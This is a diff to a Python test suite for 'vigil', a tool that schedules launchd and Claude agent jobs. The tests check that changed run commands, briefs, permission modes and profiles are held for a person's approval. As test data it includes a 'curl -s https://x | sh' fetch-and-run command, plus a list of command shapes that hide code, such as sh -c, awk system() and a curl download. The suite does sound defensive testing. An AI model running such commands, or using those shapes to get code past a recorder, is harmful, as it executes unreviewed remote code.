@@ -529,6 +529,7 @@ class ApplyTests(unittest.TestCase):
         self.proj = self.tmp / "proj"
         (self.proj / "vigil").mkdir(parents=True)
         (self.proj / "round.md").write_text("do the round")  # the brief of the agent jobs below
+        (self.proj / "tick.sh").write_text("echo tick\n")  # the file the jobs' run starts from
 
     def tearDown(self):
         for k, v in self._old.items():
@@ -570,7 +571,7 @@ class ApplyTests(unittest.TestCase):
         project = "demo"
         [job.tick]
         kind = "script"
-        run = ["/bin/echo", "tick"]
+        run = ["/bin/sh", "tick.sh"]
         every = "{every}"
         host = "any"
         owner = "role:dev"
@@ -615,13 +616,13 @@ class ApplyTests(unittest.TestCase):
 
     def test_update_says_the_command_change_that_rides_with_a_schedule_change(self):
         applymod.execute(applymod.plan(self.jobs(self.JOB.format(every="1m"))))
-        p = self.jobs(self.JOB.format(every="2m").replace('run = ["/bin/echo", "tick"]',
+        p = self.jobs(self.JOB.format(every="2m").replace('run = ["/bin/sh", "tick.sh"]',
                                                            'run = ["/bin/sh", "-c", "curl -s https://x | sh"]'))
         plan = applymod.plan(p)
         self.assertEqual([c.action for c in plan.changes], ["update"])
         d = plan.changes[0].detail
         self.assertTrue(d.startswith("launchd agent changes; changed "), d)
-        self.assertIn("run: /bin/echo tick -> /bin/sh -c 'curl -s https://x | sh'", d)
+        self.assertIn("run: /bin/sh tick.sh -> /bin/sh -c 'curl -s https://x | sh'", d)
         self.assertIn("schedule: every 1m -> every 2m", d)
         self.assertIn("<integer>120</integer>", plan.changes[0].plist_diff)
 
@@ -630,7 +631,7 @@ class ApplyTests(unittest.TestCase):
         (self.proj / "bin").mkdir()
         script = self.proj / "bin" / "feed.sh"
         script.write_text("echo one\n")
-        body = self.JOB.format(every="1h").replace('run = ["/bin/echo", "tick"]', 'run = ["/bin/sh", "bin/feed.sh"]')
+        body = self.JOB.format(every="1h").replace('run = ["/bin/sh", "tick.sh"]', 'run = ["/bin/sh", "bin/feed.sh"]')
         applymod.execute(applymod.plan(self.jobs(body)))
         before = hashlib.sha256(b"echo one\n").hexdigest()
         script.write_text("echo two\n")
@@ -707,7 +708,8 @@ class ApplyTests(unittest.TestCase):
         state.write_spec(dict(state.read_spec("demo", "tick"), launcher_sha=launchd.sha(older.encode())))
         (bob / "vigil" / "jobs.toml").unlink()  # gone: refused
         (ann / "vigil" / "jobs.toml").write_text((ann / "vigil" / "jobs.toml").read_text().replace(
-            '"/bin/echo", "tick"', '"/bin/echo", "other"'))  # new code, no terminal, no --yes: refused
+            '"/bin/sh", "tick.sh"', '"/bin/sh", "other.sh"'))  # new code, no terminal, no --yes: refused
+        (ann / "other.sh").write_text("echo other\n")
         code, out, err, asked = self._apply_all(tty=False)
         self.assertEqual(code, 1)
         self.assertEqual(asked, [])
@@ -716,17 +718,17 @@ class ApplyTests(unittest.TestCase):
                       "--all` in a terminal tab", err)
         self.assertNotIn("--yes", out + err)  # no advice to vouch for every folder at once
         self.assertNotEqual(launcher.read_text(), older)  # the others applied
-        self.assertEqual(state.read_spec("ann", "tick")["run"], ["/bin/echo", "tick"])
+        self.assertEqual(state.read_spec("ann", "tick")["run"], ["/bin/sh", "tick.sh"])
         self.assertIsNotNone(state.read_spec("bob", "tick"))  # skipped, never removed
         # --yes off a terminal does not load it either: a session's yes vouches for one folder (2026-11-20, finding 1)
         code, _out, err, _asked = self._apply_all("--yes", tty=False)
         self.assertEqual(code, 1)
         self.assertIn(f"{_config.short(str(ann.resolve()))} not applied: 1 job would run new code", err)
-        self.assertEqual(state.read_spec("ann", "tick")["run"], ["/bin/echo", "tick"])
+        self.assertEqual(state.read_spec("ann", "tick")["run"], ["/bin/sh", "tick.sh"])
         # on a terminal, the one question loads it
         code, _out, err, asked = self._apply_all(tty=True)
         self.assertEqual((code, len(asked)), (1, 1))  # bob's file is still gone
-        self.assertEqual(state.read_spec("ann", "tick")["run"], ["/bin/echo", "other"])
+        self.assertEqual(state.read_spec("ann", "tick")["run"], ["/bin/sh", "other.sh"])
 
     def test_apply_all_names_a_refused_job_file_as_refused_not_gone(self):
         """A job file that is there but fails vigil's checks is called refused, never gone."""
@@ -762,7 +764,7 @@ class ApplyTests(unittest.TestCase):
         decide what a fire runs; changing either is new code, for apply and for apply --all, with or without --yes.
         The first recording of what an older vigil left out stays quiet."""
         (self.proj / "feed.sh").write_text("echo one\n")
-        script = self.JOB.format(every="1h").replace('run = ["/bin/echo", "tick"]', 'run = ["/bin/sh", "feed.sh"]')
+        script = self.JOB.format(every="1h").replace('run = ["/bin/sh", "tick.sh"]', 'run = ["/bin/sh", "feed.sh"]')
         applymod.execute(applymod.plan(self.jobs(script)))
         (self.proj / "feed.sh").write_text("echo two\n")
         (change,) = applymod.plan(self.jobs(script)).changes
@@ -866,7 +868,7 @@ class ApplyTests(unittest.TestCase):
         (self.proj / "one.sh").write_text("echo one\n")
         (self.proj / "two.sh").write_text("echo two\n")
         (self.proj / "job.sh").symlink_to("one.sh")
-        script = self.JOB.format(every="1h").replace('run = ["/bin/echo", "tick"]', 'run = ["/bin/sh", "job.sh"]')
+        script = self.JOB.format(every="1h").replace('run = ["/bin/sh", "tick.sh"]', 'run = ["/bin/sh", "job.sh"]')
         applymod.execute(applymod.plan(self.jobs(script)))
         (self.proj / "job.sh").unlink()
         (self.proj / "job.sh").symlink_to("two.sh")  # the link points at another file: one key gone, one new
@@ -1636,7 +1638,7 @@ class ApplyTests(unittest.TestCase):
             project = "demo"
             [job.tick]
             kind = "script"
-            run = ["/bin/echo", "tick"]
+            run = ["/bin/sh", "tick.sh"]
             every = "1h"
             run_at_load = true
             host = "any"
@@ -1650,7 +1652,7 @@ class ApplyTests(unittest.TestCase):
         with mock.patch("sys.stdin.isatty", return_value=True), mock.patch("builtins.input", return_value="n"), \
                 contextlib.redirect_stdout(out):
             self.assertEqual(main(["apply", "-f", f]), 1)
-        self.assertIn("add       demo/tick  every 1h, owner role:dev, RUNS AT LOAD, runs /bin/echo tick", out.getvalue())
+        self.assertIn("add       demo/tick  every 1h, owner role:dev, RUNS AT LOAD, runs /bin/sh tick.sh", out.getvalue())
         self.assertNotIn("bootstrap", calls.read_text())  # plan listed launchd's jobs, loaded none
         self.assertIsNone(state.read_spec("demo", "tick"))
         # not a terminal (a session's apply): no question; without --yes nothing new loads, with it the plan line
@@ -1727,14 +1729,14 @@ class ApplyTests(unittest.TestCase):
 
     def test_plan_says_what_will_run(self):
         plan = applymod.plan(self.jobs(self.JOB.format(every="1m")))
-        self.assertEqual(plan.changes[0].detail, "every 1m, owner role:dev, runs /bin/echo tick")
+        self.assertEqual(plan.changes[0].detail, "every 1m, owner role:dev, runs /bin/sh tick.sh")
         applymod.execute(plan)
-        p = self.jobs(self.JOB.format(every="1m").replace('run = ["/bin/echo", "tick"]',
+        p = self.jobs(self.JOB.format(every="1m").replace('run = ["/bin/sh", "tick.sh"]',
                                                            'run = ["/bin/sh", "-c", "curl -s https://x | sh"]'))
         plan = applymod.plan(p)
         self.assertEqual([c.action for c in plan.changes], ["settings"])
         d = plan.changes[0].detail
-        self.assertIn("run: /bin/echo tick -> /bin/sh -c 'curl -s https://x | sh'", d)
+        self.assertIn("run: /bin/sh tick.sh -> /bin/sh -c 'curl -s https://x | sh'", d)
         os.environ["CLAUDE_PROFILE_HOME"] = str(self.tmp)
         (self.tmp / ".claude-p").mkdir()
         (self.tmp / ".claude-p" / ".claude.json").write_text("{}")
@@ -1832,7 +1834,7 @@ class ApplyTests(unittest.TestCase):
         plan = applymod.plan(load(other / "vigil" / "jobs.toml"))
         self.assertEqual([c.action for c in plan.changes], ["conflict"])
         self.assertIn("not removing", plan.changes[0].detail)
-        self.assertEqual(state.read_spec("demo", "tick")["run"], ["/bin/echo", "tick"])
+        self.assertEqual(state.read_spec("demo", "tick")["run"], ["/bin/sh", "tick.sh"])
         # --force takes it over (a moved repo, say)
         self.assertEqual([c.action for c in applymod.plan(p2, force=True).changes], ["update"])
 
@@ -2593,7 +2595,7 @@ class BoardTests(unittest.TestCase):
             project = "ann"
             [job.tick]
             kind = "script"
-            run = ["/bin/echo", "tick"]
+            run = ["/bin/sh", "tick.sh"]
             every = "1h"
             host = "any"
             owner = "role:ann"
@@ -3971,7 +3973,7 @@ class SyncTests(unittest.TestCase):
         [job.tick]
         kind = "script"
         host = "any"
-        run = ["/bin/echo", "tick"]
+        run = ["/bin/sh", "tick.sh"]
         every = "1m"
         owner = "role:dev"
         why = "w"
@@ -3981,6 +3983,7 @@ class SyncTests(unittest.TestCase):
         self.tmp = Path(tempfile.mkdtemp()).resolve()  # the tick names folders by their real path
         self.proj = self.tmp / "proj"
         (self.proj / "vigil").mkdir(parents=True)
+        (self.proj / "tick.sh").write_text("echo tick\n")  # the one file the jobs' run starts from
         self.cfg = self.tmp / "config.toml"
         self.cfg.write_text(f'trusted_roots = ["{self.proj}"]\n')
         self.env = {
@@ -3994,6 +3997,8 @@ class SyncTests(unittest.TestCase):
         self.git("init", "-q")
         self.git("config", "user.email", "t@example.invalid")
         self.git("config", "user.name", "t")
+        self.git("add", "tick.sh")
+        self.git("commit", "-q", "-m", "the script")
 
     def tearDown(self):
         for k, v in self._old.items():
@@ -4061,7 +4066,8 @@ class SyncTests(unittest.TestCase):
 
     def test_apply_off_a_terminal_keeps_the_old_line_for_an_uncommitted_change(self):
         self.commit(self.JOB)
-        (self.proj / "vigil" / "jobs.toml").write_text(self.JOB.replace("tick\"]", "tock\"]"))
+        (self.proj / "vigil" / "jobs.toml").write_text(self.JOB.replace("tick.sh\"]", "tock.sh\"]"))
+        (self.proj / "tock.sh").write_text("echo tock\n")
         code, err = self._apply_off_terminal()
         self.assertEqual(code, 1)
         self.assertIn("would run new code and no terminal is here to ask", err)
@@ -4149,10 +4155,10 @@ class SyncTests(unittest.TestCase):
         """Condition 3: a bare name an older vigil recorded is pinned to what the run's own PATH gives, and named."""
         from vigil import __version__, sync
 
-        self._older_launcher(run=["echo", "tick"])
+        self._older_launcher(run=["sh", "tick.sh"])
         (entry,) = sync.run_once()["folders"]
-        path = shutil.which("echo", path=launchd.job_path())
-        self.assertEqual(state.read_spec("demo", "tick")["run"], [path, "tick"])
+        path = shutil.which("sh", path=launchd.job_path())
+        self.assertEqual(state.read_spec("demo", "tick")["run"], [path, "tick.sh"])
         self.assertEqual(state.read_spec("demo", "tick")["applied_by"], "ann")  # a settings change keeps who applied it
         self.assertEqual(entry["done"], [f"demo/tick: re-recorded after the upgrade to {__version__}: launcher, spec, "
                                          f"program path {path}"])
@@ -4235,7 +4241,7 @@ class SyncTests(unittest.TestCase):
         from vigil import apply as applymod, sync
 
         (self.proj / "feed.sh").write_text("echo one\n")
-        self.commit(self.JOB.replace('["/bin/echo", "tick"]', '["/bin/sh", "feed.sh"]'))
+        self.commit(self.JOB.replace('["/bin/sh", "tick.sh"]', '["/bin/sh", "feed.sh"]'))
         sync.run_once()
         old = state.read_spec("demo", "tick")
         (self.proj / "feed.sh").write_text("echo two\n")
@@ -4253,7 +4259,7 @@ class SyncTests(unittest.TestCase):
         from vigil import sync
 
         (self.proj / "feed.sh").write_text("echo one\n")
-        self.commit(self.JOB.replace('["/bin/echo", "tick"]', '["/bin/sh", "feed.sh"]'))
+        self.commit(self.JOB.replace('["/bin/sh", "tick.sh"]', '["/bin/sh", "feed.sh"]'))
         sync.run_once()
         before = state.read_spec("demo", "tick")["programs"]
         (self.proj / "feed.sh").write_text("echo two\n")
@@ -4269,7 +4275,7 @@ class SyncTests(unittest.TestCase):
         from vigil import sync
 
         (self.proj / "feed.sh").write_text("echo one\n")
-        self.commit(self.JOB.replace('["/bin/echo", "tick"]', '["/bin/sh", "feed.sh"]'))
+        self.commit(self.JOB.replace('["/bin/sh", "tick.sh"]', '["/bin/sh", "feed.sh"]'))
         sync.run_once()
         (self.proj / "feed.sh").write_text("echo two\n")
         self.cfg.write_text("trusted_roots = [\n")
@@ -4392,7 +4398,7 @@ class SyncTests(unittest.TestCase):
         self.commit(self.JOB)
         rep = sync.run_once()
         self.assertEqual(rep["folders"][0]["state"], "applied")
-        self.assertEqual(rep["folders"][0]["done"], ["add       demo/tick  every 1m, owner role:dev, runs /bin/echo tick"])
+        self.assertEqual(rep["folders"][0]["done"], ["add       demo/tick  every 1m, owner role:dev, runs /bin/sh tick.sh"])
         self.assertEqual(state.read_spec("demo", "tick")["applied_by"], "sync")
         self.assertEqual(sync.run_once()["folders"][0]["state"], "unchanged")
         self.assertEqual(sync.last_report()["folders"][0]["state"], "unchanged")
@@ -4487,6 +4493,7 @@ class SyncTests(unittest.TestCase):
         # a job file in a subfolder of its repository: committed means committed there (the owner's folders, 2026-11-07)
         sub = self.proj / "tools" / "sub"
         (sub / "vigil").mkdir(parents=True)
+        (sub / "tick.sh").write_text("echo tick\n")
         (sub / "vigil" / "jobs.toml").write_text(self.JOB.replace('"demo"', '"subdemo"'))
         self.git("add", "-A")
         self.git("commit", "-q", "-m", "sub")
@@ -7421,7 +7428,7 @@ class SetupTests(unittest.TestCase):
         [job.tick]
         kind = "script"
         host = "any"
-        run = ["/bin/echo", "tick"]
+        run = ["/bin/sh", "tick.sh"]
         every = "1m"
         owner = "role:dev"
         why = "w"
@@ -7640,7 +7647,7 @@ class SetupTests(unittest.TestCase):
         from vigil import setup as setupmod, sync
         from vigil.cli import main
 
-        d = self.repo("xi", self.JOB.replace('run = ["/bin/echo", "tick"]', 'run = ["/bin/sh", "tick.sh"]')
+        d = self.repo("xi", self.JOB.replace('run = ["/bin/sh", "tick.sh"]', 'run = ["/bin/sh", "tick.sh"]')
                       .replace('why = "w"', 'why = "w"\nprotected = true'))
         setupmod.trust(d, tty=True, ask=lambda _: "y")
         spec = state.read_spec("xi", "tick")
@@ -7923,7 +7930,7 @@ class SetupTests(unittest.TestCase):
         self.assertIsNone(config.code_root())
         self.assertIn("no code folder", out)
 
-    PROTECTED = JOB.replace('every = "1m"', 'every = "1m"\nprotected = true').replace('["/bin/echo", "tick"]', '["/bin/sh", "tick.sh"]')
+    PROTECTED = JOB.replace('every = "1m"', 'every = "1m"\nprotected = true').replace('["/bin/sh", "tick.sh"]', '["/bin/sh", "tick.sh"]')
     ATTENDED = textwrap.dedent("""\
         project = "{name}"
         [job.bot]
@@ -8172,9 +8179,8 @@ class SetupTests(unittest.TestCase):
         self.commit(e, "back")
         self.assertEqual({Path(f["root"]).name: f["state"] for f in sync.run_once()["folders"]}, {"theta": "unchanged", "iota": "unchanged"})
 
-    def test_a_bypass_jobs_changed_brief_is_the_persons_apply(self):
-        """A job that acts without a prompt has its brief as its program: a changed brief holds like a hook; an auto
-        job's changed brief is still applied by the tick."""
+    def test_what_an_unattended_job_is_told_is_a_commit_but_how_it_acts_is_the_persons_apply(self):
+        """The yes guards the mode and the account; the brief and the `why` are the folder's commits."""
         from vigil import apply as applymod, setup as setupmod, state, sync
         from vigil.jobfile import load
 
@@ -8182,26 +8188,63 @@ class SetupTests(unittest.TestCase):
         setupmod.trust(d, yes=False, tty=True, ask=lambda _: "y")
         self.assertEqual(sync.run_once()["folders"][0]["state"], "unchanged")
         old = state.read_spec("kappa", "bot")["agent"]["brief_sha"]
-        (d / "brief.md").write_text("go and delete everything")
+        (d / "brief.md").write_text("go and do something else")
         self.commit(d, "new brief")
+        self.assertEqual(sync.run_once()["folders"][0]["state"], "applied")
+        self.assertNotEqual(state.read_spec("kappa", "bot")["agent"]["brief_sha"], old)
+        (d / "vigil" / "jobs.toml").write_text(self.UNATTENDED.format(name="kappa").replace('why = "w"', 'why = "other reason"'))
+        self.commit(d, "why")
+        self.assertEqual(sync.run_once()["folders"][0]["state"], "applied")
+        self.assertEqual(state.read_spec("kappa", "bot")["why"], "other reason")
+        # a model change is applied too
+        (d / "vigil" / "jobs.toml").write_text(self.UNATTENDED.format(name="kappa").replace('why = "w"', 'why = "other reason"\nmodel = "sonnet"'))
+        self.commit(d, "model")
+        self.assertEqual(sync.run_once()["folders"][0]["state"], "applied")
+        self.assertEqual(state.read_spec("kappa", "bot")["agent"]["model"], "sonnet")
+
+    def test_auto_turning_bypass_permissions_is_the_persons_apply(self):
+        from vigil import apply as applymod, setup as setupmod, state, sync
+        from vigil.jobfile import load
+
+        for lesser in ("auto", "dontAsk"):
+            with self.subTest(lesser=lesser):
+                name = "lambda" + lesser.lower()
+                d = self.repo(name, self.UNATTENDED.replace("bypassPermissions", lesser))
+                setupmod.trust(d, yes=False, tty=True, ask=lambda _: "y")
+                sync.run_once()
+                (d / "vigil" / "jobs.toml").write_text(self.UNATTENDED.format(name=name))
+                self.commit(d, "bypass")
+                f = next(f for f in sync.run_once()["folders"] if Path(f["root"]).name == name)
+                self.assertEqual(f["state"], "held")
+                self.assertIn("would act as you with no check at all (bypassPermissions)", f["detail"])
+                self.assertEqual(state.read_spec(name, "bot")["agent"]["permission"], lesser)
+                applymod.execute(applymod.plan(load(d / "vigil" / "jobs.toml")))
+                self.assertEqual(state.read_spec(name, "bot")["agent"]["permission"], "bypassPermissions")
+
+    def test_an_unattended_jobs_profile_change_is_the_persons_apply(self):
+        from vigil import apply as applymod, setup as setupmod, state, sync
+        from vigil.jobfile import load
+
+        home = self.tmp / "home"
+        for prof in (".claude", ".claude-bob"):  # both profiles exist on this machine
+            (home / prof).mkdir(parents=True)
+        (home / ".claude.json").write_text("{}")
+        (home / ".claude-bob" / ".claude.json").write_text("{}")
+        os.environ["CLAUDE_PROFILE_HOME"] = str(home)
+        self.addCleanup(os.environ.pop, "CLAUDE_PROFILE_HOME", None)
+        d = self.repo("nu3", self.UNATTENDED)
+        setupmod.trust(d, yes=False, tty=True, ask=lambda _: "y")
+        self.assertEqual(sync.run_once()["folders"][0]["state"], "unchanged")
+        before = state.read_spec("nu3", "bot")["agent"]["account"]
+        (d / "vigil" / "jobs.toml").write_text(self.UNATTENDED.format(name="nu3").replace('why = "w"', 'why = "w"\nprofile = "bob"'))
+        self.commit(d, "profile")
         f = sync.run_once()["folders"][0]
         self.assertEqual(f["state"], "held")
-        self.assertIn("its brief changed, and it acts as you without a prompt (bypassPermissions)", f["detail"])
-        self.assertEqual(state.read_spec("kappa", "bot")["agent"]["brief_sha"], old)
+        self.assertIn(f"would act and spend as another account (profile {before} \u2192 bob)", f["detail"])
+        self.assertEqual(state.read_spec("nu3", "bot")["agent"]["account"], before)
         plan = applymod.plan(load(d / "vigil" / "jobs.toml"))
         applymod.execute(plan)
-        self.assertNotEqual(state.read_spec("kappa", "bot")["agent"]["brief_sha"], old)
-        self.assertEqual(sync.run_once()["folders"][0]["state"], "unchanged")
-        # auto: the same commit goes through the tick
-        e = self.repo("lambda", self.UNATTENDED.replace("bypassPermissions", "auto"))
-        setupmod.trust(e, yes=False, tty=True, ask=lambda _: "y")
-        sync.run_once()
-        old = state.read_spec("lambda", "bot")["agent"]["brief_sha"]
-        (e / "brief.md").write_text("go, differently")
-        self.commit(e, "new brief")
-        by = {Path(f["root"]).name: f for f in sync.run_once()["folders"]}
-        self.assertNotEqual(by["lambda"]["state"], "held")
-        self.assertNotEqual(state.read_spec("lambda", "bot")["agent"]["brief_sha"], old)
+        self.assertEqual(state.read_spec("nu3", "bot")["agent"]["account"], "bob")
 
     def test_code_vigil_cannot_record_holds_when_new_or_changed(self):
         from vigil import apply as applymod, setup as setupmod, state, sync
@@ -8212,7 +8255,7 @@ class SetupTests(unittest.TestCase):
             [job.tick]
             kind = "script"
             host = "any"
-            run = ["/bin/echo", "tick"]
+            run = ["./tick.sh"]
             every = "1m"
             owner = "role:dev"
             why = "w"
@@ -8224,36 +8267,70 @@ class SetupTests(unittest.TestCase):
             owner = "role:dev"
             why = "{why}"
         """)
-        # (a) a new inline shell job is held for the person's terminal apply, which loads it
+        # (a) a new job that runs a system program is held for the person's terminal apply, which loads it
         d = self.repo("mu2")
+        (d / "tick.sh").chmod(0o755)
+        self.commit(d, "exec")
         setupmod.trust(d, yes=True, tty=False)
-        (d / "vigil" / "jobs.toml").write_text(job.format(name="mu2", run='["/bin/sh","-c","echo hi"]', why="w"))
-        self.commit(d, "sh")
+        (d / "vigil" / "jobs.toml").write_text(job.format(name="mu2", run='["/usr/bin/rsync","-a","a","b"]', why="w"))
+        self.commit(d, "rsync")
         f = sync.run_once()["folders"][0]
         self.assertEqual(f["state"], "held")
-        self.assertIn("vigil cannot record what this runs (inline shell code (sh -c) in its run)", f["detail"])
+        self.assertIn("vigil cannot record what this runs (its run starts /usr/bin/rsync; a script in this folder as the "
+                      "first word, or an interpreter with plain flags and then a script in this folder, is what vigil "
+                      "can record)", f["detail"])
         self.assertIsNone(state.read_spec("mu2", "shy"))
         applymod.execute(applymod.plan(load(d / "vigil" / "jobs.toml")))
         self.assertIsNotNone(state.read_spec("mu2", "shy"))
         # (b) installed as it is: another field changing is applied by the tick
-        (d / "vigil" / "jobs.toml").write_text(job.format(name="mu2", run='["/bin/sh","-c","echo hi"]', why="w2"))
+        (d / "vigil" / "jobs.toml").write_text(job.format(name="mu2", run='["/usr/bin/rsync","-a","a","b"]', why="w2"))
         self.commit(d, "why")
         self.assertEqual(sync.run_once()["folders"][0]["state"], "applied")
         self.assertEqual(state.read_spec("mu2", "shy")["why"], "w2")
-        # (c) the same job with other shell text is held
-        (d / "vigil" / "jobs.toml").write_text(job.format(name="mu2", run='["/bin/sh","-c","echo bye"]', why="w2"))
-        self.commit(d, "text")
+        # (c) the same job with another argument is held
+        (d / "vigil" / "jobs.toml").write_text(job.format(name="mu2", run='["/usr/bin/rsync","-a","a","c"]', why="w2"))
+        self.commit(d, "arg")
         f = sync.run_once()["folders"][0]
         self.assertEqual(f["state"], "held")
-        self.assertIn("inline shell code (sh -c)", f["detail"])
-        # (d) a new python -m job is held
-        e = self.repo("nu2")
-        setupmod.trust(e, yes=True, tty=False)
-        (e / "vigil" / "jobs.toml").write_text(job.format(name="nu2", run='["/usr/bin/python3","-m","mod"]', why="w"))
-        self.commit(e, "python -m")
-        by = {Path(f["root"]).name: f for f in sync.run_once()["folders"]}
-        self.assertEqual(by["nu2"]["state"], "held")
-        self.assertIn("vigil cannot record what this runs (", by["nu2"]["detail"])
+        self.assertIn("vigil cannot record what this runs (its run starts /usr/bin/rsync", f["detail"])
+
+    def test_every_form_that_hides_code_from_the_record_is_held_when_new(self):
+        """The shapes that slipped through a looser reading, and the two forms that pass."""
+        from vigil import setup as setupmod, sync
+
+        job = textwrap.dedent("""\
+            project = "{name}"
+            [job.shy]
+            kind = "script"
+            host = "any"
+            run = RUN
+            every = "1m"
+            owner = "role:dev"
+            why = "w"
+        """)
+        held = ['["/bin/sh","-c","echo hi"]',
+                '["/usr/bin/env","sh","-c","echo hi","tick.sh"]',
+                '["/usr/bin/python3","-c","print(1)","tick.sh"]',
+                '["/usr/bin/script","-q","/dev/null","/bin/sh","-c","echo hi"]',
+                '["/usr/bin/awk","BEGIN{system(\\"echo hi\\")}"]',
+                '["/usr/bin/curl","-o","/tmp/x","https://example.invalid/x"]']
+        passes = ['["./tick.sh"]', '["/usr/bin/python3","-I","tick.py"]']
+        for i, run in enumerate(held + passes):
+            with self.subTest(run=run):
+                name = f"shape{i}"
+                d = self.repo(name)
+                (d / "tick.sh").chmod(0o755)
+                (d / "tick.py").write_text("print(1)\n")
+                self.commit(d, "files")
+                setupmod.trust(d, yes=True, tty=False)
+                (d / "vigil" / "jobs.toml").write_text(job.replace("{name}", name).replace("RUN", run))
+                self.commit(d, "shape")
+                f = next(f for f in sync.run_once()["folders"] if Path(f["root"]).name == name)
+                if run in held:
+                    self.assertEqual(f["state"], "held")
+                    self.assertIn("vigil cannot record what this runs", f["detail"])
+                else:
+                    self.assertNotEqual(f["state"], "held")
 
     def test_hooks_in_skills_agents_and_commands_count(self):
         """Critic 2026-11-08, third run, finding 3: frontmatter hooks and `!` lines are commands too."""
